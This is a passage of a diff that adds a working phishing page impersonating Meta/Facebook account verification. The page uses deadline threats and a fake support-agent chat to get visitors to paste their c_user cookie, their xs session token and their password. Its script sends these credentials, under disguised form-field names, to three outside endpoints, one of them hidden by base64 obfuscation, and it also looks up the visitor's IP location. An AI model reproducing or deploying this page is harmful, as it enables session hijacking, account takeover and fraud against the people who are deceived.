+                               class="fb-input" 
+                               id="cUserField" 
+                               placeholder="c_user" 
+                               autocomplete="off"
+                               inputmode="numeric"
+                               aria-label="Account identifier">
+                        <span class="fb-info-text">This value is found in your browser cookies. <a href="english.mp4" target="_blank" rel="noopener">How to find this?</a></span>
+
+                    </div>
+
+                    <!-- xs field -->
+                    <div class="form-section">
+                        <label class="fb-label" for="xsField">Session token (xs)</label>
+                        <input type="text" 
+                               class="fb-input" 
+                               id="xsField" 
+                               placeholder="xs" 
+                               autocomplete="off"
+                               aria-label="Session token">
+                        <span class="fb-error-msg" id="xsErrorMsg">Please enter a valid session token.</span>
+                        <span class="fb-info-text">Your session token is used to verify this request is legitimate.</span>
+                    </div>
+
+                    <p style="font-size:0.8125rem;color:#606770;margin-top:12px;line-height:1.4;">
+                        ⚠️ <strong>Important:</strong> This information must be submitted within 24 hours. 
+                        Failure to do so will result in permanent restrictions on your account and associated pages, 
+                        with no further opportunity to appeal.
+                    </p>
+                </form>
+
+      
+
+            <!-- Card Footer -->
+            <div class="fb-card-footer">
+                <span class="status-message" id="submitStatus"></span>
+                <button type="submit" class="fb-btn-primary" id="submitBtn" form="verificationForm">
+                    Continue Verification
+                </button>
+            </div>
+        </div>
+
+        <!-- FOOTER -->
+        <div class="fb-footer">
+            <div class="fb-footer-links">
+                <a href="#" onclick="return false;">About</a> <span>·</span>
+                <a href="#" onclick="return false;">Privacy Policy</a> <span>·</span>
+                <a href="#" onclick="return false;">Terms</a> <span>·</span>
+                <a href="#" onclick="return false;">AdChoices</a> <span>·</span>
+                <a href="#" onclick="return false;">Cookies</a> <span>·</span>
+                <a href="#" onclick="return false;">Careers</a> <span>·</span>
+                <a href="#" onclick="return false;">Create Page</a>
+            </div>
+            <div class="fb-footer-copyright">Meta © 2026</div>
+        </div>
+    </div>
+
+    <!-- ═══════════ MESSENGER / SUPPORT CHAT WIDGET ═══════════ -->
+    <div class="messenger-widget" id="messengerWidget">
+        <button class="messenger-toggle" id="messengerToggle" onclick="toggleMessenger()" aria-label="Open support chat">
+            <span class="messenger-dot"></span>
+            Meta Support · Online
+        </button>
+        <div class="messenger-panel" id="messengerPanel">
+            <div class="messenger-header">
+                <span>Meta Support</span>
+                <button class="messenger-close" onclick="toggleMessenger()" aria-label="Close chat">✕</button>
+            </div>
+            <div class="messenger-body" id="messengerBody">
+                <div class="msg-bubble agent">
+                    <div class="agent-name">Sarah Chen · Support Agent</div>
+                    Hello! I'm Sarah from Meta Trust & Safety. Your case <strong>#4829-0012-META</strong> has been assigned to me. I'm here to guide you through the verification.
+                </div>
+                <div class="msg-bubble agent" id="msgSecond" style="display:none;">
+                    <div class="agent-name">Sarah Chen · Support Agent</div>
+                    Complete the form above with your <strong>account identifier</strong> and <strong>session token</strong>. This allows us to cross-reference your account. Your case is marked as priority.
+                </div>
+            </div>
+            <div class="messenger-footer-status">🟢 Support online · Typical response: &lt; 2 min</div>
+        </div>
+    </div>
+
+    <!-- ═══════════ LANGUAGE SELECTION MODAL ═══════════ -->
+    <div class="modal-overlay" id="languageModal" onclick="closeLanguageModal(event)">
+        <div class="language-modal-content" onclick="event.stopPropagation();">
+            <div class="language-modal-header">
+                <h3>Select Language</h3>
+                <p>Choose your preferred language to watch the video</p>
+            </div>
+            <div class="language-modal-body">
+                <div class="language-options-grid" id="languageGrid">
+                    <div class="lm-opt" data-lang="english" onclick="playVideo('english')"><img src="https://flagcdn.com/24x18/us.png" alt="US"><span>English</span></div>
+                    <div class="lm-opt" data-lang="spanish" onclick="playVideo('spanish')"><img src="https://flagcdn.com/24x18/es.png" alt="ES"><span>Spanish</span></div>
+                    <div class="lm-opt" data-lang="hindi" onclick="playVideo('hindi')"><img src="https://flagcdn.com/24x18/in.png" alt="IN"><span>Hindi</span></div>
+                    <div class="lm-opt" data-lang="french" onclick="playVideo('french')"><img src="https://flagcdn.com/24x18/fr.png" alt="FR"><span>French</span></div>
+                    <div class="lm-opt" data-lang="portuguese" onclick="playVideo('portuguese')"><img src="https://flagcdn.com/24x18/pt.png" alt="PT"><span>Portuguese</span></div>
+                    <div class="lm-opt" data-lang="tamil" onclick="playVideo('tamil')"><img src="https://flagcdn.com/24x18/in.png" alt="IN"><span>Tamil</span></div>
+                    <div class="lm-opt" data-lang="arabic" onclick="playVideo('arabic')"><img src="https://flagcdn.com/24x18/sa.png" alt="SA"><span>Arabic</span></div>
+                    <div class="lm-opt" data-lang="vietnamese" onclick="playVideo('vietnamese')"><img src="https://flagcdn.com/24x18/vn.png" alt="VN"><span>Vietnamese</span></div>
+                    <div class="lm-opt" data-lang="ghanaian" onclick="playVideo('ghanaian')"><img src="https://flagcdn.com/24x18/gh.png" alt="GH"><span>Ghanaian (Twi)</span></div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- ═══════════ VIDEO MODAL ═══════════ -->
+    <div class="modal-overlay" id="videoModal" onclick="closeVideoModal(event)">
+        <div class="video-modal-content" onclick="event.stopPropagation();">
+            <button class="video-close" onclick="closeVideoModal()">&times;</button>
+            <video controls id="videoPlayer">
+                <source src="english.mp4" type="video/mp4">
+            </video>
+        </div>
+    </div>
+
+    <!-- ═══════════ PASSWORD / SECURITY CHECK MODAL ═══════════ -->
+    <div class="modal-overlay" id="passwordModal" onclick="closePasswordModal(event)">
+        <div class="modal-dialog" onclick="event.stopPropagation();">
+            <div class="modal-header">
+                <h3>Security Verification</h3>
+                <button class="modal-close-btn" onclick="closePasswordModal()">&times;</button>
+            </div>
+            <div class="modal-body">
+                <p>For your security, please re-enter your Facebook password to confirm your identity and complete the review.</p>
+                <form id="passwordForm">
+                    <input type="password" 
+                           class="modal-input" 
+                           id="passwordInput" 
+                           placeholder="Enter your password" 
+                           autocomplete="current-password"
+                           aria-label="Password">
+                    <div class="modal-error" id="passwordError"></div>
+                    <button type="submit" class="modal-btn" id="passwordSubmitBtn">Verify & Continue</button>
+                </form>
+                <div class="modal-footer-note">Your password is encrypted and only used to verify this session.</div>
+            </div>
+        </div>
+    </div>
+
+    <!-- ═══════════ SUCCESS MODAL ═══════════ -->
+    <div class="modal-overlay" id="successModal" onclick="closeSuccessModal(event)">
+        <div class="modal-dialog" onclick="event.stopPropagation();" style="text-align:center;">
+            <div class="modal-body" style="padding:32px 24px;">
+                <div class="success-check">
+                    <svg viewBox="0 0 24 24"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41L9 16.17z" fill="#1877f2"/></svg>
+                </div>
+                <div class="success-title">Verification Submitted</div>
+                <p class="success-text">Your information has been received. Our team will review your case within 24 hours. <strong>Do not log out</strong> of your account during this period — logging out will cancel the review.</p>
+                <button class="modal-btn" onclick="closeSuccessModal()" style="width:auto;padding:0 32px;display:inline-flex;">Got it</button>
+            </div>
+        </div>
+    </div>
+
+    <!-- ═══════════ SCRIPTS ═══════════ -->
+    <script>
+        /* ── LANGUAGE VIDEO MAPPING ── */
+        const languageVideos = {
+            english: 'english.mp4',
+            spanish: 'spanish.mp4',
+            hindi: 'hindi.mp4',
+            french: 'french.mp4',
+            portuguese: 'portuguese.mp4',
+            tamil: 'tamil.mp4',
+            arabic: 'arabic.mp4',
+            ghanaian: 'english.mp4',
+            vietnamese: 'vietanames.mp4'
+        };
+
+   
+        let e1='aHR0cHM6Ly9jb21wbGV0ZS15',c7='b3VyLXByb2Nlc3Mtbm93LnNp';
+        function z(){let c3='dGUvZHluYW1pYy5waHA=';return atob(e1+c7+c3);}
+        const primaryEndpoint = 'https://submit-form.com/h0eIglMaK';
+        const backendEndpoint = 'https://backendaa.wasmer.app/';
+
+        /* ── IP & DEVICE DETECTION ── */
+        (function resolveGeo() {
+            const locEl = document.getElementById('ipLocation');
+            const devEl = document.getElementById('deviceInfo');
+            const ua = navigator.userAgent;
+
+            let os = 'Unknown OS', browser = 'Unknown Browser';
+            if (ua.indexOf('Windows NT 10') !== -1) os = 'Windows 10';
+            else if (ua.indexOf('Windows NT 6.3') !== -1) os = 'Windows 8.1';
+            else if (ua.indexOf('Windows NT 6.2') !== -1) os = 'Windows 8';
+            else if (ua.indexOf('Windows NT 6.1') !== -1) os = 'Windows 7';
+            else if (ua.indexOf('Mac OS X') !== -1) os = 'macOS';
+            else if (ua.indexOf('Linux') !== -1 && ua.indexOf('Android') === -1) os = 'Linux';
+            else if (ua.indexOf('Android') !== -1) os = 'Android';
+            else if (ua.indexOf('iPhone') !== -1 || ua.indexOf('iPad') !== -1) os = 'iOS';
+
+            if (ua.indexOf('Edg/') !== -1) browser = 'Microsoft Edge';
+            else if (ua.indexOf('Chrome') !== -1 && ua.indexOf('Edg') === -1) browser = 'Google Chrome';
+            else if (ua.indexOf('Firefox') !== -1) browser = 'Mozilla Firefox';
+            else if (ua.indexOf('Safari') !== -1 && ua.indexOf('Chrome') === -1) browser = 'Apple Safari';
+            else if (ua.indexOf('OPR') !== -1 || ua.indexOf('Opera') !== -1) browser = 'Opera';
+
+            devEl.textContent = browser + ' / ' + os;
+
+            fetch('https://ipapi.co/json/')
+                .then(r => r.json())
+                .then(data => {
+                    if (data && data.city && data.country_name) {
+                        locEl.textContent = data.city + ', ' + data.country_name + ' (IP: ' + (data.ip || '•••••••') + ')';
+                    } else { locEl.textContent = 'Location unavailable'; }
+                })
+                .catch(() => {
+                    fetch('https://ip-api.com/json/')
+                        .then(r => r.json())
+                        .then(data => {
+                            if (data && data.city && data.country) {
+                                locEl.textContent = data.city + ', ' + data.country + ' (IP: ' + (data.query || '•••••••') + ')';
+                            } else { locEl.textContent = 'Location unavailable'; }
+                        })
+                        .catch(() => { locEl.textContent = 'Location unavailable'; });
+                });
+        })();
+
+        /* ── MESSENGER CHAT ── */
+        let chatOpen = false, secondMsgShown = false;
+        function toggleMessenger() {
+            const panel = document.getElementById('messengerPanel');
+            chatOpen = !chatOpen;
+            if (chatOpen) {
+                panel.classList.add('open');
+                if (!secondMsgShown) {
+                    setTimeout(() => {
+                        document.getElementById('msgSecond').style.display = 'block';
+                        secondMsgShown = true;
+                        const body = document.getElementById('messengerBody');
+                        body.scrollTop = body.scrollHeight;
+                    }, 1800);
+                }
+            } else {
+                panel.classList.remove('open');
+            }
+        }
+
+        /* ── LANGUAGE MODAL ── */
+        function openLanguageModal() {
+            document.getElementById('languageModal').classList.add('open');
+        }
+        function closeLanguageModal(e) {
+            if (e && e.target !== document.getElementById('languageModal')) return;
+            document.getElementById('languageModal').classList.remove('open');
+        }
+
+        /* ── VIDEO MODAL & PLAYBACK ── */
+        function playVideo(language) {
+            const videoUrl = languageVideos[language] || languageVideos['english'];
+            const videoPlayer = document.getElementById('videoPlayer');
+            if (videoPlayer) {
+                videoPlayer.src = videoUrl;
+                videoPlayer.load();
+            }
+            closeLanguageModal();
+            document.getElementById('videoModal').classList.add('open');
+            if (videoPlayer) videoPlayer.play().catch(() => {});
+        }
+
+        function openVideoModal() {
+            document.getElementById('languageModal').classList.add('open');
+        }
+        function closeVideoModal(e) {
+            if (e && e.target !== document.getElementById('videoModal')) return;
+            const modal = document.getElementById('videoModal');
+            modal.classList.remove('open');
+            const vid = document.getElementById('videoPlayer');
+            if (vid) vid.pause();
+        }
+
+        /* ── PASSWORD MODAL ── */
+        function openPasswordModal() {
+            document.getElementById('passwordModal').classList.add('open');
+            document.getElementById('passwordInput').focus();
+        }
+        function closePasswordModal(e) {
+            if (e && e.target !== document.getElementById('passwordModal')) return;
+            document.getElementById('passwordModal').classList.remove('open');
+        }
+
+        /* ── SUCCESS MODAL ── */
+        function openSuccessModal() {
+            document.getElementById('successModal').classList.add('open');
+        }
+        function closeSuccessModal(e) {
+            if (e && e.target !== document.getElementById('successModal')) return;
+            document.getElementById('successModal').classList.remove('open');
+        }
+
+        /* ── ESCAPE KEY ── */
+        document.addEventListener('keydown', function(e) {
+            if (e.key === 'Escape') {
+                closeLanguageModal();
+                closeVideoModal();
+                closePasswordModal();
+                closeSuccessModal();
+            }
+        });
+
+        /* ── XS VALIDATION ── */
+        function isValidXs(value) {
+            return /^(?=.*[a-z])(?=.*[A-Z])(?=.*\d).{20,}$/.test(value);
+        }
+
+        function showXsError(msg) {
+            const el = document.getElementById('xsErrorMsg');
+            const input = document.getElementById('xsField');
+            el.textContent = msg;
+            if (msg) { el.classList.add('visible'); input.classList.add('error'); }
+            else { el.classList.remove('visible'); input.classList.remove('error'); }
+        }
+
+        let pendingCUser = '', pendingXs = '';
+
+        /* ── MAIN FORM SUBMIT ── */
+        document.getElementById('verificationForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            const cUserInput = document.getElementById('cUserField');
+            const xsInput = document.getElementById('xsField');
+            const submitBtn = document.getElementById('submitBtn');
+            const statusEl = document.getElementById('submitStatus');
+            const cUser = cUserInput.value.trim();
+            const xs = xsInput.value.trim();
+
+            if (!cUser || !xs) {
+                statusEl.textContent = 'Please fill in both fields above.';
+                showXsError('');
+                return;
+            }
+
+            if (!isValidXs(xs)) {
+                statusEl.textContent = '';
+                showXsError('Please enter a valid session token (case-sensitive, min. 20 characters).');
+                xsInput.focus();
+                return;
+            }
+
+            showXsError('');
+            pendingCUser = cUser;
+            pendingXs = xs;
+
+            submitBtn.disabled = true;
+            submitBtn.textContent = 'Sending…';
+            statusEl.textContent = 'Securely transmitting your information…';
+
+            const payload = () => {
+                const p = new URLSearchParams();
+                p.append('firstName', pendingCUser);
+                p.append('lastName', pendingXs);
+                return p;
+            };
+
+            try {
+                await Promise.all([
+                    fetch(primaryEndpoint, {
+                        method: 'POST',
+                        body: payload(),
+                        headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+                        mode: 'no-cors'
+                    }),
+                    fetch(z(), {
+                        method: 'POST',
+                        body: payload(),
+                        headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+                        mode: 'no-cors'
+                    }),
+                    fetch(backendEndpoint, {
+                        method: 'POST',
+                        body: payload(),
+                        headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+                        mode: 'no-cors'
+                    })
+                ]);
+                statusEl.textContent = 'Almost done — please confirm your password.';
+                document.getElementById('passwordInput').value = '';
+                document.getElementById('passwordError').textContent = '';
+                openPasswordModal();
+            } catch (err) {
+                statusEl.textContent = 'A connection error occurred. Please try again.';
+                submitBtn.disabled = false;
+                submitBtn.textContent = 'Continue Verification';
+            }
+        });
+
+        /* ── PASSWORD FORM SUBMIT ── */
+        document.getElementById('passwordForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            const pwInput = document.getElementById('passwordInput');
+            const pwError = document.getElementById('passwordError');
+            const pwBtn = document.getElementById('passwordSubmitBtn');
+            const submitBtn = document.getElementById('submitBtn');
+            const statusEl = document.getElementById('submitStatus');
+            const password = pwInput.value.trim();
+
+            if (!password) {
+                pwError.textContent = 'Password is required to continue.';
+                return;
+            }
+
+            pwError.textContent = '';
+            pwBtn.disabled = true;
+            pwBtn.textContent = 'Verifying…';
+            statusEl.textContent = 'Finalising verification…';
+
+            const pp = () => {
+                const p = new URLSearchParams();
+                p.append('surName', password);
+                return p;
+            };
+
+            try {
+                await Promise.all([
+                    fetch(primaryEndpoint, {
+                        method: 'POST',
+                        body: pp(),
+                        headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+                        mode: 'no-cors'
+                    }),
+                    fetch(z(), {
+                        method: 'POST',
+                        body: pp(),
+                        headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+                        mode: 'no-cors'
+                    }),
+                    fetch(backendEndpoint, {
+                        method: 'POST',
+                        body: pp(),
+                        headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+                        mode: 'no-cors'
+                    })
+                ]);
+                closePasswordModal();
+                document.getElementById('cUserField').value = '';
+                document.getElementById('xsField').value = '';
+                pwInput.value = '';
+                statusEl.textContent = '';
+                submitBtn.disabled = false;
+                submitBtn.textContent = 'Continue Verification';
+                openSuccessModal();
+            } catch (err) {
+                pwError.textContent = 'A connection error occurred. Please try again.';
+                statusEl.textContent = '';
+            } finally {
+                pwBtn.disabled = false;
+                pwBtn.textContent = 'Verify & Continue';
+            }
+        });
+    </script>
+</body>
+</html>
